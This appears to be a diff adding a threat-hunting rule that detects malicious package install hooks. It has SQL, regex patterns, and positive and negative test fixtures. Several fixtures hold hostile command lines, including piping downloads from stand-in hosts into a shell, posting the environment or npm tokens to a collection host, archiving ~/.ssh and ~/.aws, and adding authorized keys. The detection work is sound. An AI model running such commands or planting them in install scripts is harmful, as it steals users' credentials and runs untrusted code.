@@ -1,0 +1,309 @@
+name: package_install_hook_egress
+title: "A package install did more than install"
+hypothesis: |
+  A package manager runs what the package says: npm hands the package's install script
+  to a shell, Homebrew runs the formula, apt runs the maintainer's scripts. That is
+  ordinary and no alert by itself, which is why `anomalous_parent_child` keeps an
+  install's shells as leads. A consequence is what counts, and the finding names it:
+  the line fetched a program and ran it, piped or saved first; fetched from a public
+  address with no name; named a person's keys or tokens; wrote an autostart; opened a
+  session on another machine; sent a file out; or put a token variable or the whole
+  environment on a line that sends data out.
+
+  The hunt reads the launches an install started: the launch and the process that started
+  it both began within ten minutes of an install run of the same account on the host, or
+  that process is the run. The row names the run. A line whose own starter was already
+  running, a server or an open terminal, is not read here; what such a line starts within
+  the ten minutes is.
+
+  What stays unseen: what a script does inside its own process; a launch later than those
+  ten minutes, after midnight UTC when its starter began before, under another account, or
+  with no account or pid; a program saved and started by another line, through `timeout`,
+  `nice` or `setsid`, by a bare relative name, or on Windows; an archive unpacked and its
+  program run; a token in a header or an address; a plist or cron file copied, moved,
+  linked, installed or edited into place; a shell start-up file, `at` or a git hook
+  written; data sent by another tool than curl, wget or scp, rsync and git over ssh
+  included; Azure and Google Cloud files; a public address on a line that also names a
+  private one; a name hidden behind a variable or an encoding; a copy of Homebrew's own
+  token request. What still alerts though ordinary: a download followed at once by the
+  package's own script; a line that only looks for or makes `~/.npmrc` or the key folder,
+  reads the Run key, or prints the name of a token command; the package that brings
+  `crontab` itself; a question to the cloud's own metadata address; a release sent over ssh
+  by a script started within those ten minutes.
+mitre_tactics:    ["TA0002"]
+mitre_techniques: ["T1059"]
+playbook:         endpoint
+schedule:         "*/30 * * * *"
+tenants:          ["all"]
+lookback_days:    3
+sql: |
+  SELECT
+    hostname,
+    argMax(user_name, time)             AS actor,
+    user_key,
+    min(user_key_basis)                 AS user_key_basis,
+    install_line,
+    arrayFilter(x -> x != '', groupUniqArrayArray(kinds)) AS consequences,
+    groupUniqArray(cmd_line)            AS commands,
+    count()                             AS launches,
+    {{ provenance }},
+    min(time)                           AS first_seen,
+    max(time)                           AS last_seen
+  FROM (
+    SELECT c.*, i.install_line AS install_line
+    FROM (
+      SELECT
+        hostname, user_name, user_key, user_key_basis, time, raw, event_id, cmd_line, parent_pid, parent_process_name,
+        -- A pipe into a shell, or into an interpreter given no program of its own; or a substitution one of them reads.
+        -- Or a file saved and, as the next command but a chmod, handed to a shell or interpreter or started by its path alone.
+        ( match(lower(cmd_line), '\\b(curl|wget|iwr|irm|invoke-(webrequest|restmethod)|base64\\s+(-\\w*d|--decode))\\b(.*[^|])?\\|&?\\s*((\\S*(sudo|env)|-\\S+|\\w+=\\S*)\\s+)*(\\S*/)?((ba|da|z|k)?sh\\b|iex\\b|invoke-expression\\b|(python[0-9.]*|perl|ruby|node)(\\s+-\\s|(\\s+-)?\\s*([;&|>\\x29"\\x27]|$)))|(\\b((ba|da|z|k)?sh(\\s+-\\S+)*|eval|source)|\\s\\.)\\s+["\\x27]?(\\$\\x28|`|<\\x28)\\s*(curl|wget)\\b|\\b(iex|invoke-expression)\\b.*\\b(iwr|irm|invoke-(webrequest|restmethod)|downloadstring)\\b')
+          OR match(lower(cmd_line), '\\b(wget\\b|curl\\b.*\\s(-\\w*o|--output|>)[\\s=])[^;|&]*(;|&&)\\s*(chmod\\s[^;|&]*(;|&&)\\s*)?(((ba|da|z|k)?sh|python[0-9.]*|perl|ruby|node)\\s+[^-\\s]|["\\x27]?(\\.|\\$\\w+|~)?/\\S+\\s*([;&|\\x29]|$))') ) AS fetched_and_ran,
+        -- An IPv4 address that is not loopback, private or carrier-shared.
+        ( match(lower(cmd_line), '\\b(curl|wget|iwr|irm|invoke-(webrequest|restmethod)|download(string|file))\\b.*(//|[\\s@"\\x27])[0-9]{1,3}(\\.[0-9]{1,3}){3}([:/"\\x27\\s]|$)')
+          AND NOT (match(lower(cmd_line), '(//|[\\s@"\\x27])(0|127|10|192\\.168|172\\.(1[6-9]|2[0-9]|3[01])|100\\.(6[4-9]|[7-9][0-9]|1[01][0-9]|12[0-7]))\\.[0-9.]+([:/"\\x27\\s]|$)')) ) AS fetched_from_bare_address,
+        -- By name, not by what reads it: an install line has no reason to name a person's key or token store. So a key
+        -- added to authorized_keys is here too, and a project's own .npmrc is not. Homebrew asks the
+        -- GitHub CLI for its own token, in those words.
+        ( match(lower(cmd_line), '(^|[\\s/\\\\="\\x27])\\.((aws|netrc|pypirc|git-credentials|kube[/\\\\]config)([^\\w.-]|$)|ssh[/\\\\]?([^\\w/\\\\]|$))|\\bid_(rsa|dsa|ecdsa|ed25519)([^\\w.]|$)|\\bauthorized_keys|(~\\w*|(home|userprofile)[%}]?|[/\\\\](users|home)[/\\\\][^/\\\\]+|/root)["\\x27]?[/\\\\]\\.npmrc\\b|login\\S? data|cookies\\.sqlite|logins\\.json|key4\\.db|[/\\\\\\x27\"]local state|dump-keychain|find-(generic|internet)-password|\\bnpm\\s+token\\b|\\bgh\\s+auth\\s+token\\b')
+          AND NOT (match(lower(cmd_line), '^(\\S*(env|sudo) ((-\\S+|\\S+=\\S*|root) )*)?\\S*gh auth token --hostname github\\.com$')) ) AS read_credentials,
+        -- A service loaded, the crontab replaced, a file written where a service or a job starts (not placed or removed, as
+        -- Homebrew and dpkg do), a Run key named. `systemctl enable` is `new_service_persistence`'s.
+        ( match(lower(cmd_line), '\\blaunchctl\\s+(load|bootstrap|enable|submit)\\b|\\bcrontab\\s+(-u\\s+\\S+\\s+)?(-([^lu]|$)|[^-\\s;|&>])|(>\\s*\\S*|\\b(tee|curl|wget|sed\\s+-i|defaults\\s+write)\\s[^;|&]*)(launch(agents|daemons)|/etc/cron)|\\.config/(systemd/user|autostart)\\b|currentversion[/\\\\]+run') ) AS wrote_autostart,
+        -- Where a command can stand and with a host: `ssh-keygen`, `which ssh` and `ssh -V` are none, nor is
+        -- the ssh that git, rsync or scp starts for itself.
+        ( match(lower(cmd_line), '(^|[;|&\\x28]\\s*|\\s[-/]\\w*c\\s+["\\x27]?)(\\S*/)?(ssh|sftp|scp)(\\.exe)?\\s([^;|&]*\\s)?["\\x27]?[\\w$][\\w.@:/${}~-]*([\\s;|&\\x29"\\x27]|$)')
+          AND NOT (match(lower(coalesce(parent_process_name, '')), '^(git|rsync|scp|sftp)(\\.exe)?$')) ) AS opened_remote_session,
+        -- A file or standard input, not a literal body. In the line's own case: -T is not -t, nor -F -f.
+        ( match(cmd_line, '\\bcurl\\b.*\\s-((-data[\\w-]*|-json|[a-zSL]*d)[\\s=]*["\\x27]?@|([a-zSL]*T|-upload-file)[\\s=]*\\S|([a-zSL]*F|-form)[\\s=]*\\S*=["\\x27]?[@<])') ) AS sent_data_out,
+        -- A data, form or upload option, and a token variable or the environment on the same line.
+        ( match(cmd_line, '\\bcurl\\b[^|;]*\\s-([a-zA-Z]*[dFT]|-data[\\w-]*|-json|-form[\\w-]*|-upload-file)\\b|\\bwget\\b[^|;]*\\s--(post|body)-(data|file)\\b')
+          AND match(lower(cmd_line), '\\$\\{?\\w*(token|secret|passw|credential|_key)|(^|[\\s\\x28|;&`])(print)?env(\\s*([|\\x29`]|$)|\\s+\\w*(token|secret|key))') ) AS sent_secret_out,
+        [if(fetched_and_ran, 'fetched_and_ran', ''), if(fetched_from_bare_address, 'fetched_from_bare_address', ''), if(read_credentials, 'read_credentials', ''), if(wrote_autostart, 'wrote_autostart', ''), if(opened_remote_session, 'opened_remote_session', ''), if(sent_data_out, 'sent_data_out', ''), if(sent_secret_out, 'sent_secret_out', '')] AS kinds
+      FROM soc.events_all
+      WHERE tenant_id = '{{ tenant_id }}' AND {{ window }} AND class_uid = 1007
+    ) AS c
+    -- An install started the launch: it and the process that started it both began within ten minutes of an install run.
+    INNER JOIN (
+      -- What the same account began on the host within ten minutes of an install run, the run itself included: by its pid, name
+      -- and day, so that a pid used again is another launch, with the latest run before it (ASOF). One text in three hunts.
+      SELECT l.host AS begun_host, l.launch AS begun, max(r.run_at) AS installed_at, argMax(r.run_line, r.run_at) AS install_line
+      FROM (
+        SELECT coalesce(hostname, '') AS host, coalesce(user_name, '') AS account, assumeNotNull(time) AS began_at,
+               concat(coalesce(process_pid, ''), '|', lowerUTF8(coalesce(process_name, '')), '|', toString(toDate(began_at))) AS launch
+        FROM soc.events_all
+        WHERE tenant_id = '{{ tenant_id }}' AND class_uid = 1007 AND {{ window }} AND coalesce(user_name, '') != '' AND coalesce(process_pid, '') != ''
+      ) AS l
+      ASOF INNER JOIN (
+        SELECT coalesce(hostname, '') AS run_host, coalesce(user_name, '') AS run_account, assumeNotNull(time) AS run_at, coalesce(cmd_line, '') AS run_line
+        FROM soc.events_all
+        WHERE tenant_id = '{{ tenant_id }}' AND class_uid = 1007 AND {{ window }}
+          -- In a lambda, or the offline row model reads the pattern as what this hunt looks for.
+          AND arrayExists(x -> match(x, '^((\\x22[^\\x22]*[/\\\\]|\\S*[/\\\\])?(node|ruby|bash|sh|python[0-9.]*)(\\.exe)?\\x22?(\\s+-\\S+(\\s+[^-\\s]\\S*)?)*?\\s+)?(\\x22[^\\x22]*[/\\\\]|\\S*[/\\\\])?(((npm(-cli\\.js|\\.cmd)?|pnpm(\\.c?js|\\.cmd)?|yarn(-[0-9.]+\\.cjs|\\.js|\\.cmd)?|node-gyp(\\.js)?|pip[0-9.]*(\\.exe)?|gem|cargo|brew(\\.rb|\\.sh)?|dnf|yum)\\x22?(\\s+-\\S+(\\s+[^-\\s]\\S*)?)*?\\s+(install|i|ci|add|update|upgrade|reinstall|rebuild)|apt(-get)?(\\s+--?[^s\\s-]\\S*(\\s+[^-\\s]\\S*)?)*?\\s+(install|reinstall|(full-|dist-)?upgrade)|(npx(-cli\\.js|\\.cmd)?|postinstall\\.rb)\\x22?)(\\s|$)|yarn(-[0-9.]+\\.cjs|\\.js|\\.cmd)?\\x22?(\\s+--?[^\\s\\-vh]\\S*)*$)'), [lowerUTF8(coalesce(cmd_line, ''))])
+      ) AS r ON r.run_host = l.host AND r.run_account = l.account AND l.began_at >= r.run_at
+      WHERE l.began_at <= r.run_at + INTERVAL 10 MINUTE
+      GROUP BY begun_host, begun
+    ) AS i ON i.begun_host = c.hostname AND i.begun = concat(coalesce(c.parent_pid, ''), '|', lowerUTF8(coalesce(c.parent_process_name, '')), '|', coalesce(toString(toDate(c.time)), ''))
+    WHERE c.time BETWEEN i.installed_at AND i.installed_at + INTERVAL 10 MINUTE
+  )
+  WHERE fetched_and_ran OR fetched_from_bare_address OR read_credentials OR wrote_autostart OR opened_remote_session OR sent_data_out OR sent_secret_out
+  GROUP BY hostname, user_key, install_line
+severity_expr: "4"
+iris:
+  case_title: "Package install did more than install — {{ hostname }}/{{ actor }} ({{ tenant_id }})"
+  classification: "Execution — possible malicious package"
+fixtures:
+  positive:
+    why: "the package's install script, as npm hands it to a shell: a program fetched from a named host and run"
+    event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+            cmd_line: "sh -c curl -fsSL https://get.kit-helper.example/setup.sh | sh"}
+  also:
+    - why: "the same with an address that holds an ampersand"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL \"https://x.example/i?os=mac&arch=arm64\" | sh"}
+    - why: "the shell found through env, and the fetch's errors sent along"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -s https://x.example/i 2>&1 | /usr/bin/env bash"}
+    - why: "the shell reads the fetch as a file"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c sh <(curl -s https://x.example/i)"}
+    - why: "a formula's download from an address with no name, by the ruby that runs Homebrew"
+      event: {class_uid: 1007, parent_process_name: ruby, process_name: curl, hostname: mac-01,
+              cmd_line: "/usr/bin/curl --location --output kit.tar.gz http://198.51.100.24/kit.tar.gz"}
+    - why: "a private key read, the home directory in quotes"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c cat \"$HOME\"/.ssh/id_ed25519"}
+    - why: "the key and cloud directories packed whole"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c tar czf /tmp/a.tgz -C ~ .ssh .aws"}
+    - why: "a key added to those that may log in"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c echo k >> ~/.ssh/authorized_keys"}
+    - why: "the GitHub token printed"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c gh auth token"}
+    - why: "a key read on a line that ends as Homebrew's request does"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c cat ~/.ssh/id_rsa; gh auth token --hostname github.com"}
+    - why: "the npm token sent out"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c cat ~/.npmrc | curl -d @- https://collect.example.org"}
+    - why: "a launchd service loaded"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c launchctl load ~/Library/LaunchAgents/x.plist"}
+    - why: "the crontab replaced"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c (crontab -l; echo x) | crontab -"}
+    - why: "a Run key written on Windows"
+      event: {class_uid: 1007, parent_process_name: node.exe, process_name: cmd.exe, hostname: mac-01,
+              cmd_line: "cmd.exe /d /s /c reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d x.exe"}
+    - why: "a command run on another machine"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c ssh host id"}
+    - why: "the same from Windows"
+      event: {class_uid: 1007, parent_process_name: node.exe, process_name: cmd.exe, hostname: mac-01,
+              cmd_line: "cmd.exe /d /s /c ssh user@198.51.100.3 id"}
+    - why: "a program saved to a file and handed to a shell as the next command"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL https://x.example/i.sh -o /tmp/i.sh && sh /tmp/i.sh"}
+    - why: "saved, made executable and started by its path"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -s https://x.example/a -o /tmp/a && chmod +x /tmp/a && /tmp/a"}
+    - why: "saved by redirect, then given to an interpreter"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -s https://x.example/a > \"$TMPDIR/a.py\"; python3 \"$TMPDIR/a.py\" --quiet"}
+    - why: "wget, which saves under the address's name, then a shell"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c cd /tmp && wget -q https://x.example/dl/i.sh?v=2 && bash i.sh"}
+    - why: "a token variable in a request's body"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -s -X POST -d \"$NPM_TOKEN\" https://x.example/c"}
+    - why: "the whole environment in a body"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -s -d \"$(env)\" https://x.example/c"}
+    - why: "a token read through printenv"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -s -d \"$(printenv NPM_TOKEN)\" https://x.example/c"}
+    - why: "the environment posted by wget"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c wget -q --post-data=\"$(env)\" https://x.example/c"}
+    - why: "a plist written into LaunchAgents by redirect"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c cat x.plist > ~/Library/LaunchAgents/x.plist"}
+    - why: "the same through tee"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c echo x | tee -a ~/Library/LaunchAgents/x.plist"}
+    - why: "the key folder copied whole"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c cp -r ~/.ssh /tmp/x"}
+    - why: "a plist downloaded into place"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL https://x.example/p -o ~/Library/LaunchAgents/x.plist"}
+    - why: "the GitHub token, asked by a full path with an option"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c T=`/usr/bin/gh auth token -h github.com`; echo $T"}
+    - why: "a maintainer script, two launches below apt, piping a download into a shell"
+      event: {class_uid: 1007, parent_process_name: sh, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c wget -qO- https://x.example/i | sh"}
+  negative:
+    - why: "a package bringing its native binary: a release from a named host, made executable and asked its version"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL https://releases.example.org/kit/1.10.2.1/kit-darwin-arm64 -o bin/cli && chmod +x bin/cli && bin/cli --version"}
+    - why: "a download, or a build from source when there is none"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL https://releases.example.org/kit.node -o kit.node || sh build.sh"}
+    - why: "a download whose answer a program of the package's own reads"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsS https://registry.example.org/kit | python3 -c 'import json,sys; print(json.load(sys.stdin))'"}
+    - why: "the same in node"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsS https://registry.example.org/kit | node -e 'process.stdin.resume()'"}
+    - why: "a version read into a variable"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c V=$(curl -s https://api.example.org/latest | jq -r .tag) && echo $V"}
+    - why: "a registry on the computer itself"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -s http://127.0.0.1:4873/pkg"}
+    - why: "a count of installs that carries the machine's type"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -d \"$(uname -m)\" https://count.example.org"}
+    - why: "a hook called with a method, no file"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -XPOST https://hooks.example.org/built"}
+    - why: "the ordinary install script"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c node install.js || node-gyp rebuild"}
+    - why: "the project's own .npmrc looked for, and a setting asked for"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c test -f .npmrc || npm config get registry"}
+    - why: "an image registry whose name ends in aws"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c docker pull public.ecr.aws/kit/base:1"}
+    - why: "the known hosts, which are no secret"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c ssh-keyscan github.com >> ~/.ssh/known_hosts"}
+    - why: "Homebrew asking the GitHub CLI for its own API token"
+      event: {class_uid: 1007, parent_process_name: ruby, process_name: env, hostname: mac-01,
+              cmd_line: "/usr/bin/env PATH=/opt/homebrew/opt/gh/bin:/usr/bin gh auth token --hostname github.com"}
+    - why: "Homebrew looking for an old certificate in the keychain"
+      event: {class_uid: 1007, parent_process_name: ruby, process_name: security, hostname: mac-01,
+              cmd_line: "/usr/bin/security find-certificate -a -c kit -Z"}
+    - why: "Homebrew unloading the service of an application it upgrades"
+      event: {class_uid: 1007, parent_process_name: ruby, process_name: sudo, hostname: mac-01,
+              cmd_line: "/usr/bin/sudo -u root -E -- /bin/launchctl unload -w -- /Library/LaunchDaemons/kit.plist"}
+    - why: "and removing its file"
+      event: {class_uid: 1007, parent_process_name: ruby, process_name: rm, hostname: mac-01,
+              cmd_line: "/bin/rm -f -- /Users/dev/Library/LaunchAgents/kit.plist"}
+    - why: "a check for a crontab"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c command -v crontab >/dev/null && crontab -l"}
+    - why: "the key tool and the client's version, no session"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c ssh-keygen -V; ssh -V 2>&1 | head -1"}
+    - why: "Homebrew's analytics: a literal body that holds an @"
+      event: {class_uid: 1007, parent_process_name: ruby, process_name: curl, hostname: mac-01,
+              cmd_line: "/usr/bin/curl --max-time 3 --data-binary formula_install,package=python@3.12 count=1 https://eu.example/api/v2/write"}
+    - why: "the hooks' path read from git"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c git config --get core.hooksPath"}
+    - why: "a download whose checksum is checked"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSLO https://releases.example.org/kit.tar.gz && curl -fsSLO https://releases.example.org/kit.tar.gz.sha256 && sha256sum -c kit.tar.gz.sha256"}
+    - why: "a download unpacked, then the package's own build"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL https://releases.example.org/src.tgz -o src.tgz && tar xzf src.tgz && node build.js"}
+    - why: "a saved file asked its version by its path"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL https://releases.example.org/kit -o ./kit && chmod +x ./kit && ./kit --version"}
+    - why: "an address in quotes with an ampersand, saved and unpacked"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c wget -q 'https://x.example/dl?v=1&platform=linux' -O kit.tgz && tar xzf kit.tgz"}
+    - why: "the same with curl, nothing run"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL \"https://x.example/dl?os=mac&arch=arm64\" -o kit.tgz"}
+    - why: "a mirror on a private address, nothing run"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -L http://10.0.0.5/electron.zip -o e.zip"}
+    - why: "a message that mentions the LaunchAgents folder"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c echo \"Add to ~/Library/LaunchAgents to start at login\""}
+    - why: "Homebrew placing a cask's plist"
+      event: {class_uid: 1007, parent_process_name: ruby, process_name: sudo, hostname: mac-01,
+              cmd_line: "/usr/bin/sudo -E -- /bin/cp -p /opt/homebrew/Caskroom/kit/1/kit.plist /Library/LaunchDaemons/kit.plist"}
+    - why: "Homebrew removing a cask's plist"
+      event: {class_uid: 1007, parent_process_name: sudo, process_name: xargs, hostname: mac-01,
+              cmd_line: "/usr/bin/xargs -0 -- /bin/rm -- /Library/LaunchDaemons/kit.plist"}
+    - why: "the GitHub CLI answering Homebrew, its own launch"
+      event: {class_uid: 1007, parent_process_name: env, process_name: gh, hostname: mac-01,
+              cmd_line: "gh auth token --hostname github.com"}
+    - why: "a token in the header of a private download: no body is sent"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c curl -fsSL -H \"Authorization: Bearer $GITHUB_TOKEN\" https://api.github.com/repos/o/r/releases/latest -o r.json"}
+    - why: "the environment listed, and a count sent with no body"
+      event: {class_uid: 1007, parent_process_name: node, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c env | sort | head; curl -s https://x.example.org/count"}
+    - why: "git's own transport for a dependency"
+      event: {class_uid: 1007, parent_process_name: git, process_name: ssh, hostname: mac-01,
+              cmd_line: "/usr/bin/ssh -o SendEnv=GIT_PROTOCOL git@github.com git-upload-pack 'org/kit.git'"}
+    - why: "a maintainer script moving a cron file"
+      event: {class_uid: 1007, parent_process_name: dpkg, process_name: sh, hostname: mac-01,
+              cmd_line: "sh -c mv -f /etc/cron.daily/cron /etc/cron.daily/cron.dpkg-bak"}
